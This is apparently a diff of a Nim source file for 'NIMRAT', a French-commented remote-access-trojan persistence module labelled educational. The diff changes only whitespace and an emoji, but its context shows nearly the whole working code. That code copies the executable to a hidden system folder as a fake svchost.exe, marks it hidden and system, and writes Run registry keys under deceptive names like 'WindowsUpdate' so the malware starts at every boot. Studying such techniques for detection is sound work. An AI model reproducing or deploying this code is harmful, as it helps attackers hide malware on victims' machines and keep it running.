@@ -2,7 +2,7 @@
 # MODULE 2 : REGISTRY PERSISTENCE
 # ============================================================================
 # Description : Installation de persistence via le registre Windows
-# Difficulté  : ⭐⭐ Intermédiaire
+# Difficulté  : Intermédiaire
 # Prérequis   : Droits administrateur recommandés
 # Technique   : MITRE ATT&CK T1547.001 (Registry Run Keys)
 # ============================================================================
@@ -16,7 +16,7 @@ const
   # Clés de registre pour persistence
   HKCU_RUN = r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
   HKLM_RUN = r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"
-  
+
   # Noms trompeurs pour l'entrée
   FAKE_NAMES = [
     "WindowsUpdate",
@@ -31,7 +31,7 @@ const
 # ----------------------------------------------------------------------------
 proc isAdmin(): bool =
   ## Vérifie si on a les droits administrateur
-  
+
   when defined(windows):
     try:
       let testFile = r"C:\Windows\System32\test_admin.tmp"
@@ -48,31 +48,31 @@ proc isAdmin(): bool =
 # ----------------------------------------------------------------------------
 proc installToSecureLocation(): string =
   ## Copie l'exécutable vers un emplacement difficile à trouver
-  
+
   # Emplacement cible (dossier système)
   let targetDir = r"C:\ProgramData\Microsoft\Windows\SystemData"
   let targetPath = targetDir & r"\svchost.exe"  # Nom trompeur
-  
+
   # Chemin actuel de l'exe
   let currentPath = getAppFilename()
-  
+
   try:
     # Créer le dossier s'il n'existe pas
     if not dirExists(targetDir):
       createDir(targetDir)
       echo "[+] Created directory: ", targetDir
-    
+
     # Copier l'exe
     copyFile(currentPath, targetPath)
     echo "[+] Copied to: ", targetPath
-    
+
     # Cacher le fichier et le dossier
     discard execShellCmd("attrib +h +s " & targetDir)
     discard execShellCmd("attrib +h +s " & targetPath)
     echo "[+] File hidden with system attributes"
-    
+
     return targetPath
-    
+
   except Exception as e:
     echo "[-] Failed to install: ", e.msg
     return ""
@@ -82,12 +82,12 @@ proc installToSecureLocation(): string =
 # ----------------------------------------------------------------------------
 proc addHKCUPersistence(exePath: string): bool =
   ## Ajoute une clé dans HKEY_CURRENT_USER (pas besoin d'admin)
-  
+
   let valueName = FAKE_NAMES[0]  # WindowsUpdate
-  
-  let cmd = "reg add \"" & HKCU_RUN & "\" /v " & valueName & 
+
+  let cmd = "reg add \"" & HKCU_RUN & "\" /v " & valueName &
             " /t REG_SZ /d \"" & exePath & "\" /f"
-  
+
   try:
     let output = execShellCmd(cmd)
     if output == 0:
@@ -105,16 +105,16 @@ proc addHKCUPersistence(exePath: string): bool =
 # ----------------------------------------------------------------------------
 proc addHKLMPersistence(exePath: string): bool =
   ## Ajoute une clé dans HKEY_LOCAL_MACHINE (nécessite admin)
-  
+
   if not isAdmin():
     echo "[-] Need admin rights for HKLM persistence"
     return false
-  
+
   let valueName = FAKE_NAMES[1]  # SystemUpdate
-  
-  let cmd = "reg add \"" & HKLM_RUN & "\" /v " & valueName & 
+
+  let cmd = "reg add \"" & HKLM_RUN & "\" /v " & valueName &
             " /t REG_SZ /d \"" & exePath & "\" /f"
-  
+
   try:
     let output = execShellCmd(cmd)
     if output == 0:
@@ -132,20 +132,20 @@ proc addHKLMPersistence(exePath: string): bool =
 # ----------------------------------------------------------------------------
 proc checkIfInstalled(): bool =
   ## Vérifie si la persistence est déjà installée
-  
+
   try:
     # Vérifier HKCU
     let hkcuQuery = execProcess("reg query \"" & HKCU_RUN & "\" /v " & FAKE_NAMES[0])
     if FAKE_NAMES[0] in hkcuQuery:
       echo "[*] Already installed in HKCU"
       return true
-    
+
     # Vérifier HKLM
     let hklmQuery = execProcess("reg query \"" & HKLM_RUN & "\" /v " & FAKE_NAMES[1])
     if FAKE_NAMES[1] in hklmQuery:
       echo "[*] Already installed in HKLM"
       return true
-    
+
     return false
   except:
     return false
@@ -155,11 +155,11 @@ proc checkIfInstalled(): bool =
 # ----------------------------------------------------------------------------
 proc uninstall(): bool =
   ## Retire la persistence (pour tests/nettoyage)
-  
+
   echo "[*] Uninstalling persistence..."
-  
+
   var success = true
-  
+
   # Retirer HKCU
   try:
     discard execShellCmd("reg delete \"" & HKCU_RUN & "\" /v " & FAKE_NAMES[0] & " /f")
@@ -167,7 +167,7 @@ proc uninstall(): bool =
   except:
     echo "[-] Failed to remove HKCU entry"
     success = false
-  
+
   # Retirer HKLM (si admin)
   if isAdmin():
     try:
@@ -176,7 +176,7 @@ proc uninstall(): bool =
     except:
       echo "[-] Failed to remove HKLM entry"
       success = false
-  
+
   # Supprimer le fichier copié
   try:
     let targetPath = r"C:\ProgramData\Microsoft\Windows\SystemData\svchost.exe"
@@ -186,7 +186,7 @@ proc uninstall(): bool =
   except:
     echo "[-] Failed to remove installed file"
     success = false
-  
+
   return success
 
 # ============================================================================
@@ -197,7 +197,7 @@ when isMainModule:
   echo "  NIMRAT - Registry Persistence Module"
   echo "  Educational purposes only - v1.0"
   echo "=" .repeat(60) & "\n"
-  
+
   # Menu
   echo "Options:"
   echo "  1) Install persistence"
@@ -205,14 +205,14 @@ when isMainModule:
   echo "  3) Check if installed"
   echo "  4) Exit"
   echo ""
-  
+
   stdout.write("Choose option [1-4]: ")
   let choice = readLine(stdin)
-  
+
   case choice
   of "1":
     echo "\n[*] Starting installation..."
-    
+
     # Vérifier si déjà installé
     if checkIfInstalled():
       echo "[!] Persistence already installed"
@@ -220,39 +220,39 @@ when isMainModule:
     else:
       # Copier vers emplacement sécurisé
       let securePath = installToSecureLocation()
-      
+
       if securePath.len > 0:
         # Ajouter persistence
         discard addHKCUPersistence(securePath)
-        
+
         if isAdmin():
           discard addHKLMPersistence(securePath)
         else:
           echo "[!] Not admin - HKLM persistence skipped"
-        
+
         echo "\n[+] Installation complete!"
         echo "[*] Malware will run at every system boot"
       else:
         echo "\n[-] Installation failed"
-  
+
   of "2":
     echo "\n[*] Starting uninstallation..."
     if uninstall():
       echo "\n[+] Uninstallation complete"
     else:
       echo "\n[-] Uninstallation had errors"
-  
+
   of "3":
     echo "\n[*] Checking installation status..."
     if checkIfInstalled():
       echo "[+] Persistence is INSTALLED"
     else:
       echo "[-] Persistence is NOT installed"
-  
+
   of "4":
     echo "\n[*] Exiting..."
-  
+
   else:
     echo "\n[-] Invalid choice"
-  
+
   echo ""
